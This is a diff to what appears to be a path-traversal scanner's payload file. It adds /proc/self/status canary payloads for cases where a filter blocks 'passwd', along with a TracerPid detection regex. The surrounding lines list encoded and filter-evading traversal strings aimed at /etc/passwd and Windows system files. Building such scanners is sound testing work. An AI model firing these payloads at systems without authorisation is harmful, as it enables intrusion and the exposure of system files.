@@ -13,6 +13,14 @@ payloads:
     - "..%252f..%252f..%252fetc%252fpasswd"  # double URL encode
     - "....\/....\/etc/passwd"
 
+  # Canaries for when a filter blocks "passwd". /proc/self/status
+  # has a stable, unambiguous shape (TracerPid:). /etc/hostname and
+  # /proc/self/cmdline were considered and left out: their content has no
+  # signature that a regex can tell apart from an ordinary page.
+  canaries:
+    - "../../../../proc/self/status"
+    - "/proc/self/status"
+
   windows:
     - "..\\..\\..\\windows\\win.ini"
     - "..\\..\\..\\windows\\system32\\drivers\\etc\\hosts"
@@ -39,3 +47,4 @@ match_signatures:
   - "\\[extensions\\]"
   - "daemon:.*:/bin"
   - "bin:.*:/bin"
+  - "TracerPid:\\s*\\d+"   # /proc/self/status
